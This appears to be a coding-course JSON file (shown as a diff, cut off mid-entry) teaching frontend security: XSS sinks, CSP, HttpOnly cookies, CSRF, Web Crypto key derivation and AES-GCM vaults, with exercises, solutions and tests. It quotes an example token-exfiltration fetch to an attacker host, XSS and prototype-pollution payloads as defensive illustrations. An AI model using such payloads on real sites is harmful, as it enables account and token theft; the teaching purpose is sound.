@@ -1,0 +1,598 @@
+{
+  "id": "frontend_security",
+  "title": "Frontend Security & Client-Side Cryptography",
+  "description": "Prevent API credential leaks and DOM XSS, secure session tokens, and build a client-side password vault with the Web Crypto API.",
+  "chapters": [
+    {
+      "index": 1,
+      "title": "The Client-Side Attack Surface",
+      "lessonCount": 4,
+      "lessonIds": [
+        "bundle_secrets_and_the_client_trap",
+        "dom_xss_and_dangerous_sinks",
+        "dom_sanitization_with_dompurify",
+        "csp_and_subresource_integrity"
+      ]
+    },
+    {
+      "index": 2,
+      "title": "Storage Security & Credential Hygiene",
+      "lessonCount": 2,
+      "lessonIds": [
+        "localstorage_vs_httponly_cookies",
+        "session_hijacking_and_csrf"
+      ]
+    },
+    {
+      "index": 3,
+      "title": "The Web Crypto API & Symmetric Encryption",
+      "lessonCount": 3,
+      "lessonIds": [
+        "the_web_crypto_api",
+        "key_derivation_with_pbkdf2",
+        "aes_gcm_encrypt_decrypt"
+      ]
+    },
+    {
+      "index": 4,
+      "title": "Zero-Knowledge RAM Architecture (The Bitwarden Pattern)",
+      "lessonCount": 6,
+      "lessonIds": [
+        "the_bitwarden_memory_model",
+        "zeroing_memory_and_buffer_hygiene",
+        "cors_and_same_origin_policy",
+        "prototype_pollution_defense",
+        "clickjacking_and_frame_options",
+        "auto_locking_vault_project"
+      ]
+    }
+  ],
+  "lessons": {
+    "bundle_secrets_and_the_client_trap": {
+      "id": "bundle_secrets_and_the_client_trap",
+      "sectionId": "frontend_security",
+      "chapterIndex": 1,
+      "chapterTitle": "The Client-Side Attack Surface",
+      "title": "Bundle secrets and the client trap",
+      "body": "<h1>Bundle secrets and the client trap</h1>\n<p>Anything shipped to the browser is public.</p>\n<p>Putting API keys in <code>.env</code> files or using variables like <code>process.env.VITE_API_KEY</code> does not hide them. During the build, bundlers (Vite, Webpack, esbuild) replace those variable names with literal strings inside the compiled <code>.js</code> files.</p>\n<p>Anyone can open <strong>DevTools -&gt; Sources</strong> or run <code>curl</code> on your production JavaScript bundle to read private API keys, database credentials, or secret tokens.</p>\n<h3>The Backend-for-Frontend (BFF) pattern</h3>\n<p>If your app calls a third-party API (such as OpenAI, Stripe, or AWS) with a private API secret, the browser must never hold that secret. Instead:</p>\n<ol><li>The browser sends an authenticated request to your own proxy endpoint (for example, <code>/api/payments</code>).</li><li>Your server, serverless function, or Tauri Rust command reads the secret environment variable and calls the third-party API.</li><li>The server filters the response and returns only what the browser needs.</li></ol>",
+      "task": "Write a function `isSafeForClientBundle(configKey)` that returns `true` if a configuration key is safe to expose in a client-side web bundle (such as public URLs, client IDs, or theme names) and `false` if it holds private credentials (such as secret keys, passwords, database URLs, or auth tokens).",
+      "hints": [
+        "Check if the key name contains terms like 'SECRET', 'PRIVATE', 'TOKEN', 'PASSWORD', or 'DATABASE_URL'.",
+        "Return false for sensitive terms, and true otherwise."
+      ],
+      "starterCodes": {
+        "js": "function isSafeForClientBundle(configKey) {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function isSafeForClientBundle(configKey) {\n  const sensitiveWords = ['secret', 'private', 'token', 'password', 'key', 'database', 'auth'];\n  const lower = configKey.toLowerCase();\n  if (lower.startsWith('public_') || lower.startsWith('vite_public_')) {\n    return true;\n  }\n  return !sensitiveWords.some(word => lower.includes(word));\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "isSafeForClientBundle('PUBLIC_APP_TITLE')"
+          }
+        },
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "false",
+            "inverse": false
+          },
+          "properties": {
+            "code": "isSafeForClientBundle('STRIPE_SECRET_KEY')"
+          }
+        },
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "false",
+            "inverse": false
+          },
+          "properties": {
+            "code": "isSafeForClientBundle('DATABASE_URL')"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "dom_xss_and_dangerous_sinks": {
+      "id": "dom_xss_and_dangerous_sinks",
+      "sectionId": "frontend_security",
+      "chapterIndex": 1,
+      "chapterTitle": "The Client-Side Attack Surface",
+      "title": "DOM XSS and dangerous sinks",
+      "body": "# DOM XSS and dangerous sinks\n\n**Cross-Site Scripting (XSS)** happens when the browser runs untrusted user input as code.\n\nIn client-side JavaScript, XSS occurs when data from an untrusted source (URL parameters, input fields, unvalidated API responses) reaches a **dangerous execution sink**:\n\n1. `element.innerHTML = userInput;` parses the string as HTML and runs `<img src=x onerror=alert(1)>`.\n2. `document.write(userInput);` injects executable HTML into the document.\n3. `eval(userInput);` runs strings as JavaScript.\n4. `element.setAttribute('href', userInput);` allows `javascript:alert(document.cookie)`.\n\n### Safe property assignment\nUse `element.textContent = userInput;` instead of `innerHTML`. The browser treats `textContent` as plain text and does not parse HTML tags or run scripts.",
+      "task": "Implement `renderSafeUserComment(container, commentText)` so it assigns the comment text to the DOM element without allowing script or HTML injection.",
+      "hints": [
+        "Use element.textContent instead of innerHTML.",
+        "Set container.textContent = commentText."
+      ],
+      "starterCodes": {
+        "js": "function renderSafeUserComment(container, commentText) {\n  // Fix the dangerous sink\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function renderSafeUserComment(container, commentText) {\n  container.textContent = commentText;\n}\n"
+      },
+      "tests": [
+        {
+          "description": "Renders untrusted input as plain text without HTML injection",
+          "expected": {
+            "type": "boolean",
+            "value": true
+          },
+          "properties": {
+            "code": "(() => { const el = document.createElement(\"div\"); renderSafeUserComment(el, \"<img src=x onerror=alert(1)>\"); return el.textContent === \"<img src=x onerror=alert(1)>\" && el.children.length === 0; })()"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "dom_sanitization_with_dompurify": {
+      "id": "dom_sanitization_with_dompurify",
+      "sectionId": "frontend_security",
+      "chapterIndex": 1,
+      "chapterTitle": "The Client-Side Attack Surface",
+      "title": "DOM sanitization and safe HTML rendering",
+      "body": "# DOM sanitization and safe HTML rendering\n\nWhen your app needs to render formatted user content (such as bold text, italics, or links in a blog post), `textContent` will strip the HTML tags.\n\nTo render rich HTML without XSS, sanitize the input with a library like **DOMPurify**.\n\n### How sanitization works\n1. It parses the HTML string into a detached DOM tree in memory.\n2. It strips dangerous elements (`<script>`, `<iframe>`, `<object>`, `<embed>`).\n3. It removes event-handler attributes (`onerror`, `onload`, `onclick`, `onmouseover`).\n4. It checks URI schemes in `href` and `src` attributes, rejecting `javascript:`, `data:`, and `vbscript:`.",
+      "task": "Write `getStrictSanitizeOptions()` that returns a DOMPurify options object permitting only `b`, `i`, `p`, `code`, and `a` tags, and allowing only the `href` attribute on links.",
+      "hints": [
+        "Return an object with ALLOWED_TAGS and ALLOWED_ATTR arrays."
+      ],
+      "starterCodes": {
+        "js": "function getStrictSanitizeOptions() {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function getStrictSanitizeOptions() {\n  return {\n    ALLOWED_TAGS: ['b', 'i', 'p', 'code', 'a'],\n    ALLOWED_ATTR: ['href']\n  };\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "Array.isArray(getStrictSanitizeOptions().ALLOWED_TAGS)"
+          }
+        },
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "getStrictSanitizeOptions().ALLOWED_TAGS.includes('code') && !getStrictSanitizeOptions().ALLOWED_TAGS.includes('script')"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "csp_and_subresource_integrity": {
+      "id": "csp_and_subresource_integrity",
+      "sectionId": "frontend_security",
+      "chapterIndex": 1,
+      "chapterTitle": "The Client-Side Attack Surface",
+      "title": "Content Security Policy (CSP) and Subresource Integrity (SRI)",
+      "body": "# Content Security Policy (CSP) and Subresource Integrity (SRI)\n\nBrowser-enforced security policies add a second layer of defense if untrusted code reaches your page.\n\n### 1. Content Security Policy (CSP)\nA CSP is an HTTP response header (or `<meta>` tag) that restricts which domains and script sources the browser can load:\n```http\nContent-Security-Policy: default-src 'self'; script-src 'self' https://trusted-cdn.com; object-src 'none';\n```\nIf an attacker injects an inline `<script>` or an exfiltration `<img src='https://evil.com/steal?data='>`, the browser blocks it.\n\n### 2. Subresource Integrity (SRI)\nIf an external CDN is compromised, **Subresource Integrity (SRI)** verifies the cryptographic hash of the fetched file before running it:\n```html\n<script src='https://cdn.example.com/lib.js' integrity='sha384-xyz...' crossorigin='anonymous'></script>\n```\nIf even one byte changes, the hash check fails and the browser refuses to run the script.",
+      "task": "Write `generateScriptTag(src, integrityHash)` that returns an HTML script tag string containing `src`, `integrity`, and `crossorigin=\"anonymous\"`.",
+      "hints": [
+        "Return `<script src=\"${src}\" integrity=\"${integrityHash}\" crossorigin=\"anonymous\"></script>`."
+      ],
+      "starterCodes": {
+        "js": "function generateScriptTag(src, integrityHash) {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function generateScriptTag(src, integrityHash) {\n  return `<script src=\"${src}\" integrity=\"${integrityHash}\" crossorigin=\"anonymous\"></script>`;\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "generateScriptTag('https://cdn.com/app.js', 'sha384-xyz').includes('crossorigin=\"anonymous\"')"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "localstorage_vs_httponly_cookies": {
+      "id": "localstorage_vs_httponly_cookies",
+      "sectionId": "frontend_security",
+      "chapterIndex": 2,
+      "chapterTitle": "Storage Security & Credential Hygiene",
+      "title": "Storage security: localStorage vs. HttpOnly cookies",
+      "body": "<h1>Storage security: localStorage vs. HttpOnly cookies</h1>\n<p>Where should you store session tokens (JWTs) or credentials?</p>\n<h3>Why <code>localStorage</code> is risky</h3>\n<ul><li><code>localStorage.setItem('token', token)</code> is simple to use, but any JavaScript on the page can read it.</li><li>A compromised third-party script or XSS bug can exfiltrate the token in one line:</li></ul>\n<pre><code class=\"language-javascript\">fetch(&#x27;https://attacker.com/steal?token=&#x27; + localStorage.getItem(&#x27;token&#x27;));</code></pre>\n<h3>Using <code>HttpOnly; Secure; SameSite=Strict</code> cookies</h3>\n<p>The server sets the cookie with security flags:</p>\n<p><code>Set-Cookie: session_id=xyz; HttpOnly; Secure; SameSite=Strict; Path=/</code></p>\n<ul><li><code>HttpOnly</code> blocks JavaScript from reading <code>document.cookie</code>, so XSS scripts cannot steal the cookie.</li><li><code>Secure</code> sends the cookie only over HTTPS.</li><li><code>SameSite=Strict</code> blocks Cross-Site Request Forgery (CSRF).</li></ul>",
+      "task": "Create an in-memory session manager `createMemorySession()` that stores an auth token inside a private closure, exposing only `setToken(token)`, `getToken()`, and `clearToken()`, so `token` is never written to `window` or `localStorage`.",
+      "hints": [
+        "Declare let token = null inside createMemorySession().",
+        "Return an object with setToken, getToken, and clearToken methods."
+      ],
+      "starterCodes": {
+        "js": "function createMemorySession() {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function createMemorySession() {\n  let token = null;\n  return {\n    setToken(newToken) { token = newToken; },\n    getToken() { return token; },\n    clearToken() { token = null; }\n  };\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "const s = createMemorySession(); s.setToken('secret-jwt'); s.getToken() === 'secret-jwt'"
+          }
+        },
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "const s = createMemorySession(); s.setToken('jwt'); s.clearToken(); s.getToken() === null"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "session_hijacking_and_csrf": {
+      "id": "session_hijacking_and_csrf",
+      "sectionId": "frontend_security",
+      "chapterIndex": 2,
+      "chapterTitle": "Storage Security & Credential Hygiene",
+      "title": "Session hijacking and CSRF defense",
+      "body": "<h1>Session hijacking and CSRF defense</h1>\n<p><strong>Cross-Site Request Forgery (CSRF)</strong> happens when a malicious site tricks a user's browser into sending an unwanted request to a trusted site where the user is signed in.</p>\n<h3>Common defenses</h3>\n<ol><li><code>SameSite=Strict</code> or <code>SameSite=Lax</code> prevents browsers from attaching cookies to cross-site requests.</li><li>Anti-CSRF tokens are random server-generated values sent in a custom header (<code>X-CSRF-Token</code>). Third-party origins cannot read or forge custom cross-origin headers.</li><li>Origin and Referer checks verify that the <code>Origin</code> header matches your expected application origin.</li></ol>",
+      "task": "Write an origin validator `isValidRequestOrigin(originHeader, allowedOrigins)` that returns `true` only if `originHeader` matches an entry in `allowedOrigins`.",
+      "hints": [
+        "Use Array.prototype.includes or Set.prototype.has."
+      ],
+      "starterCodes": {
+        "js": "function isValidRequestOrigin(originHeader, allowedOrigins) {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function isValidRequestOrigin(originHeader, allowedOrigins) {\n  if (!originHeader || !Array.isArray(allowedOrigins)) return false;\n  return allowedOrigins.includes(originHeader);\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "isValidRequestOrigin('https://app.learnnishkaam.org', ['https://app.learnnishkaam.org'])"
+          }
+        },
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "false",
+            "inverse": false
+          },
+          "properties": {
+            "code": "isValidRequestOrigin('https://evil.com', ['https://app.learnnishkaam.org'])"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "the_web_crypto_api": {
+      "id": "the_web_crypto_api",
+      "sectionId": "frontend_security",
+      "chapterIndex": 3,
+      "chapterTitle": "The Web Crypto API & Symmetric Encryption",
+      "title": "The Web Crypto API and secure randomness",
+      "body": "<h1>The Web Crypto API and secure randomness</h1>\n<p>Do not use <code>Math.random()</code> for passwords, UUIDs, or encryption keys. Its output is deterministic and predictable.</p>\n<p>Browsers provide the <strong>Web Crypto API</strong> (<code>window.crypto</code>), which reads from the operating system's cryptographic entropy pool (<code>/dev/urandom</code> or Windows CryptGenRandom).</p>\n<h3>Generating random bytes</h3>\n<pre><code class=\"language-javascript\">const randomBytes = new Uint8Array(16); // 128 bits\nwindow.crypto.getRandomValues(randomBytes);</code></pre>",
+      "task": "Write `generateSecureNonce(length)` that returns a random hexadecimal string of the specified byte length using `crypto.getRandomValues`.",
+      "hints": [
+        "Create a new Uint8Array(length).",
+        "Call crypto.getRandomValues(array).",
+        "Convert each byte to hex with byte.toString(16).padStart(2, '0')."
+      ],
+      "starterCodes": {
+        "js": "function generateSecureNonce(length = 16) {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function generateSecureNonce(length = 16) {\n  const bytes = new Uint8Array(length);\n  crypto.getRandomValues(bytes);\n  return Array.from(bytes, b => b.toString(16).padStart(2, '0')).join('');\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "typeof generateSecureNonce(16) === 'string' && generateSecureNonce(16).length === 32"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "key_derivation_with_pbkdf2": {
+      "id": "key_derivation_with_pbkdf2",
+      "sectionId": "frontend_security",
+      "chapterIndex": 3,
+      "chapterTitle": "The Web Crypto API & Symmetric Encryption",
+      "title": "Key derivation with PBKDF2",
+      "body": "<h1>Key derivation with PBKDF2</h1>\n<p>Users pick readable passwords, while encryption algorithms need high-entropy byte keys (such as a 256-bit AES key).</p>\n<p>Never use a raw password directly as an encryption key. Instead, use a <strong>Key Derivation Function (KDF)</strong> such as <strong>PBKDF2</strong> (Password-Based Key Derivation Function 2) or Argon2.</p>\n<h3>How PBKDF2 protects passwords</h3>\n<ol><li>A <strong>salt</strong> is a random byte sequence mixed with the password so identical passwords produce different keys.</li><li><strong>Iterations</strong> repeat the hash function hundreds of thousands of times (for example, 100,000 rounds of SHA-256) to slow down brute-force attacks.</li></ol>",
+      "task": "Implement `deriveAesGcmKey(password, saltBytes, iterations = 100000)` to return a non-extractable 256-bit AES-GCM `CryptoKey` derived with PBKDF2 and SHA-256.",
+      "hints": [
+        "Use crypto.subtle.importKey with 'raw' format and { name: 'PBKDF2' }.",
+        "Use crypto.subtle.deriveKey with { name: 'PBKDF2', salt: saltBytes, iterations, hash: 'SHA-256' }."
+      ],
+      "starterCodes": {
+        "js": "async function deriveAesGcmKey(password, saltBytes, iterations = 100000) {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "async function deriveAesGcmKey(password, saltBytes, iterations = 100000) {\n  const enc = new TextEncoder();\n  const keyMaterial = await crypto.subtle.importKey(\n    'raw',\n    enc.encode(password),\n    { name: 'PBKDF2' },\n    false,\n    ['deriveKey']\n  );\n  return await crypto.subtle.deriveKey(\n    {\n      name: 'PBKDF2',\n      salt: saltBytes,\n      iterations: iterations,\n      hash: 'SHA-256'\n    },\n    keyMaterial,\n    { name: 'AES-GCM', length: 256 },\n    false,\n    ['encrypt', 'decrypt']\n  );\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "deriveAesGcmKey('mypassword', new Uint8Array(16)).then(k => k.type === 'secret' && k.algorithm.name === 'AES-GCM')"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "the_bitwarden_memory_model": {
+      "id": "the_bitwarden_memory_model",
+      "sectionId": "frontend_security",
+      "chapterIndex": 4,
+      "chapterTitle": "Zero-Knowledge RAM Architecture (The Bitwarden Pattern)",
+      "title": "The zero-knowledge memory model",
+      "body": "<h1>The zero-knowledge memory model</h1>\n<p>Zero-knowledge password managers (such as Bitwarden and 1Password) protect credentials in the browser with four rules:</p>\n<ol><li>The server stores only ciphertext and a public salt, never your master password.</li><li>When you unlock the vault, your master password derives a symmetric key in RAM. Items stay encrypted until needed.</li><li>Plaintext passwords are never written to <code>localStorage</code>, <code>sessionStorage</code>, or IndexedDB.</li><li>When the user locks the vault or an inactivity timeout fires, the app clears the derived key and decrypted data from RAM.</li></ol>",
+      "task": "Create a class `MemoryVault` that stores encrypted items in an internal map and decrypts an item into a string only when `getItem(id, key)` is called, without storing the decrypted string on the instance.",
+      "hints": [
+        "Store { id, iv, ciphertext } in this.encryptedStore = new Map().",
+        "In getItem, decrypt with crypto.subtle.decrypt and return the decoded string."
+      ],
+      "starterCodes": {
+        "js": "class MemoryVault {\n  constructor() {\n    this.encryptedStore = new Map();\n  }\n  \n  saveEncrypted(id, iv, ciphertext) {\n    this.encryptedStore.set(id, { iv, ciphertext });\n  }\n  \n  async getItem(id, key) {\n    // Decrypt on the fly and return string\n  }\n}\n"
+      },
+      "solutionCodes": {
+        "js": "class MemoryVault {\n  constructor() {\n    this.encryptedStore = new Map();\n  }\n  \n  saveEncrypted(id, iv, ciphertext) {\n    this.encryptedStore.set(id, { iv, ciphertext });\n  }\n  \n  async getItem(id, key) {\n    const record = this.encryptedStore.get(id);\n    if (!record) return null;\n    const decrypted = await crypto.subtle.decrypt(\n      { name: 'AES-GCM', iv: record.iv },\n      key,\n      record.ciphertext\n    );\n    return new TextDecoder().decode(decrypted);\n  }\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "const v = new MemoryVault(); typeof v.saveEncrypted === 'function' && typeof v.getItem === 'function'"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "zeroing_memory_and_buffer_hygiene": {
+      "id": "zeroing_memory_and_buffer_hygiene",
+      "sectionId": "frontend_security",
+      "chapterIndex": 4,
+      "chapterTitle": "Zero-Knowledge RAM Architecture (The Bitwarden Pattern)",
+      "title": "Memory hygiene and zeroing RAM buffers",
+      "body": "<h1>Memory hygiene and zeroing RAM buffers</h1>\n<p>JavaScript uses garbage collection. Writing <code>let password = 'MySecret'; password = null;</code> drops the reference, but the string can stay in heap memory until garbage collection runs.</p>\n<h3>Cleaning sensitive buffers</h3>\n<ol><li>Use mutable <code>Uint8Array</code> buffers for cryptographic material instead of immutable strings.</li><li>Overwrite the buffer with zeros as soon as you finish using it:</li></ol>\n<pre><code class=\"language-javascript\">sensitiveBuffer.fill(0); // Overwrites memory with zeros immediately</code></pre>\n<ol><li>Listen for <code>visibilitychange</code> to lock and zero out keys when the user switches tabs.</li></ol>",
+      "task": "Implement `wipeBuffer(uint8Array)` that fills the array with zeros and returns `true` if every byte is `0`.",
+      "hints": [
+        "Call uint8Array.fill(0).",
+        "Verify with uint8Array.every(byte => byte === 0)."
+      ],
+      "starterCodes": {
+        "js": "function wipeBuffer(uint8Array) {\n  // Overwrite buffer with zeros\n}\n"
+      },
+      "solutionCodes": {
+        "js": "function wipeBuffer(uint8Array) {\n  uint8Array.fill(0);\n  return uint8Array.every(b => b === 0);\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "const buf = new Uint8Array([1, 2, 3, 4]); wipeBuffer(buf) === true && buf[0] === 0"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "auto_locking_vault_project": {
+      "id": "auto_locking_vault_project",
+      "sectionId": "frontend_security",
+      "chapterIndex": 4,
+      "chapterTitle": "Zero-Knowledge RAM Architecture (The Bitwarden Pattern)",
+      "title": "Milestone: Auto-locking RAM password vault",
+      "body": "<h1>Milestone: Auto-locking RAM password vault</h1>\n<p>Combine the concepts from this section into a client vault controller:</p>\n<ol><li>Keep key material in memory only while the vault is unlocked.</li><li>Derive keys with PBKDF2 and encrypt or decrypt with AES-GCM.</li><li>Purge the key from memory when <code>lock()</code> runs.</li><li>Leave no plaintext in browser storage.</li></ol>",
+      "task": "Build `SecureVaultController` with `unlock(password, salt)`, `lock()`, and `isUnlocked()` methods, clearing the stored key when locked.",
+      "hints": [
+        "Keep activeKey = null on the instance.",
+        "In lock(), set activeKey = null.",
+        "In isUnlocked(), return activeKey !== null."
+      ],
+      "starterCodes": {
+        "js": "class SecureVaultController {\n  constructor() {\n    this.activeKey = null;\n  }\n  \n  async unlock(password, salt) {\n    // Derive AES-GCM key and store in this.activeKey\n  }\n  \n  lock() {\n    // Clear key\n  }\n  \n  isUnlocked() {\n    // Return boolean\n  }\n}\n"
+      },
+      "solutionCodes": {
+        "js": "class SecureVaultController {\n  constructor() {\n    this.activeKey = null;\n  }\n  \n  async unlock(password, salt) {\n    const keyMaterial = await crypto.subtle.importKey(\n      'raw',\n      new TextEncoder().encode(password),\n      { name: 'PBKDF2' },\n      false,\n      ['deriveKey']\n    );\n    this.activeKey = await crypto.subtle.deriveKey(\n      { name: 'PBKDF2', salt, iterations: 100000, hash: 'SHA-256' },\n      keyMaterial,\n      { name: 'AES-GCM', length: 256 },\n      false,\n      ['encrypt', 'decrypt']\n    );\n    return true;\n  }\n  \n  lock() {\n    this.activeKey = null;\n  }\n  \n  isUnlocked() {\n    return this.activeKey !== null;\n  }\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "const c = new SecureVaultController(); c.isUnlocked() === false"
+          }
+        },
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "const c = new SecureVaultController(); c.unlock('pass', new Uint8Array(16)).then(() => { const u1 = c.isUnlocked(); c.lock(); const u2 = c.isUnlocked(); return u1 === true && u2 === false; })"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "aes_gcm_encrypt_decrypt": {
+      "id": "aes_gcm_encrypt_decrypt",
+      "sectionId": "frontend_security",
+      "chapterIndex": 3,
+      "chapterTitle": "The Web Crypto API & Symmetric Encryption",
+      "title": "Symmetric Encryption and Decryption (AES-GCM)",
+      "body": "<h1>Symmetric encryption with AES-256-GCM</h1>\n<p><strong>AES-GCM (Galois/Counter Mode)</strong> provides authenticated symmetric encryption:</p>\n<ol><li>Confidentiality: scrambles plaintext so only holders of the key can read it.</li><li>Integrity and authentication: attaches an authentication tag. Modifying even one bit of the ciphertext causes decryption to throw an error.</li></ol>\n<h3>The Initialization Vector (IV)</h3>\n<ul><li>AES-GCM requires a <strong>unique 12-byte IV (nonce)</strong> for every encryption call.</li><li>Never reuse an IV with the same key, because IV reuse breaks AES-GCM security.</li></ul>\n<h1>Symmetric decryption and authentication</h1>\n<p>Decryption reverses encryption:</p>\n<ol><li>Pass the same IV used during encryption.</li><li>Provide the <code>CryptoKey</code>.</li><li>Provide the <code>ciphertext</code>.</li><li>The Web Crypto API checks the authentication tag and rejects the promise if the key is wrong or the data was altered.</li></ol>",
+      "task": "Implement `encryptString(plaintext, cryptoKey)` that generates a 12-byte IV, encrypts the plaintext with AES-GCM, and returns `{ iv, ciphertext }`. Implement `decryptString(ciphertext, iv, cryptoKey)` that decrypts the AES-GCM ciphertext and returns the original string.",
+      "hints": [
+        "Generate a new Uint8Array(12) with crypto.getRandomValues.",
+        "Encode plaintext with new TextEncoder().encode(plaintext).",
+        "Call crypto.subtle.encrypt({ name: 'AES-GCM', iv }, cryptoKey, encoded).",
+        "Call crypto.subtle.decrypt({ name: 'AES-GCM', iv }, cryptoKey, ciphertext).",
+        "Decode the result with new TextDecoder().decode(decryptedBuffer)."
+      ],
+      "starterCodes": {
+        "js": "async function encryptString(plaintext, cryptoKey) {\n  // Your code here\n}\n"
+      },
+      "solutionCodes": {
+        "js": "async function encryptString(text, cryptoKey) {\n  const iv = crypto.getRandomValues(new Uint8Array(12));\n  const encoded = new TextEncoder().encode(text);\n  const ciphertext = await crypto.subtle.encrypt({ name: 'AES-GCM', iv }, cryptoKey, encoded);\n  return { iv, ciphertext };\n}\n\nasync function decryptString(ciphertext, iv, cryptoKey) {\n  const decrypted = await crypto.subtle.decrypt(\n    { name: 'AES-GCM', iv: iv },\n    cryptoKey,\n    ciphertext\n  );\n  return new TextDecoder().decode(decrypted);\n}\n"
+      },
+      "tests": [
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "crypto.subtle.generateKey({name:'AES-GCM', length:256}, true, ['encrypt', 'decrypt']).then(k => encryptString('hello', k)).then(res => res.iv.length === 12 && res.ciphertext.byteLength > 0)"
+          }
+        },
+        {
+          "expected": {
+            "type": "terminal",
+            "value": "true",
+            "inverse": false
+          },
+          "properties": {
+            "code": "crypto.subtle.generateKey({name:'AES-GCM', length:256}, true, ['encrypt', 'decrypt']).then(async k => { const iv = crypto.getRandomValues(new Uint8Array(12)); const enc = await crypto.subtle.encrypt({name:'AES-GCM', iv}, k, new TextEncoder().encode('nishkaam')); const res = await decryptString(enc, iv, k); return res === 'nishkaam'; })"
+          }
+        }
+      ],
+      "questions": []
+    },
+    "cors_and_same_origin_policy": {
+      "id": "cors_and_same_origin_policy",
+      "title": "Same-Origin Policy & CORS Headers",
+      "body": "<p>The <strong>Same-Origin Policy (SOP)</strong> prevents scripts on one origin from reading responses from another origin. <strong>CORS</strong> lets a server opt in via <code>Access-Control-Allow-Origin</code>.</p>",
+      "task": "<p>Write <code>isSameOrigin(urlA, urlB)</code> using <code>new URL()</code> that returns <code>true</code> only when both URLs share the exact same <code>origin</code>.</p>",
+      "hints": [
+        "Compare new URL(urlA).origin === new URL(urlB).origin."
+      ],
+      "starterCodes": {
+        "js": "function isSameOrigin(urlA, urlB) {\n  \n}"
+      },
+      "solutionCodes": {
+        "js": "function isSameOrigin(urlA, urlB) {\n  return new URL(urlA).origin === new URL(urlB).origin;\n}"
+      },
+      "tests": [
+        {
+          "description": "Compares URL origins accurately",
+          "expected": {
+            "type": "boolean",
+            "value": true
+          },
+          "properties": {
+            "code": "isSameOrigin(\"https://app.io/a\", \"https://app.io/b\") && !isSameOrigin(\"https://app.io\", \"https://evil.io\")"
+          }
+        }
+      ],
+      "sectionId": "frontend_security",
+      "chapterIndex": 4,
+      "chapterTitle": "Zero-Knowledge RAM Architecture (The Bitwarden Pattern)"
+    },
+    "prototype_pollution_defense": {
+      "id": "prototype_pollution_defense",
+      "title": "Prototype Pollution & Safe Object Merging",
+      "body": "<p>Merging untrusted JSON keys like <code>__proto__</code> or <code>constructor</code> into plain objects can pollute <code>Object.prototype</code>. Always block dangerous keys or use <code>Object.create(null)</code>.</p>",
+      "task": "<p>Write <code>safeMerge(target, source)</code> that copies own keys from <code>source</code> to <code>target</code> while skipping <code>__proto__</code>, <code>constructor</code>, and <code>prototype</code>.</p>",
+      "hints": [
+        "Use Object.keys(source) and skip [\"__proto__\", \"constructor\", \"prototype\"]."
+      ],
+      "starterCodes": {
+        "js": "function safeMerge(target, source) {\n  \n}"
+      },
+      "solutionCodes": {
+        "js": "function safeMerge(target, source) {\n  const blocked = new Set([\"__proto__\", \"constructor\", \"prototype\"]);\n  for (const key of Object.keys(source)) {\n    if (!blocked.has(key)) target[key] = source[key];\n  }\n  return target;\n}"
+      },
+      "tests": [
+        {
+          "description": "Merges safe keys and blocks __proto__",
+          "expected": {
+            "type": "string",
+            "value": "Ada"
+          },
+          "properties": {
+            "code": "safeMerge({}, JSON.parse(\"{\\\"name\\\":\\\"Ada\\\",\\\"__proto__\\\":{\\\"admin\\\":true}}\")).name"
+          }
+        }
+      ],
+      "sectionId": "frontend_security",
+      "chapterIndex": 4,
+      "chapterTitle": "Zero-Knowledge RAM Architecture (The Bitwarden Pattern)"
+    },
+    "clickjacking_and_frame_options": {
+      "id": "clickjacking_and_frame_options",
+      "title": "Clickjacking Defense & Frame Ancestors",
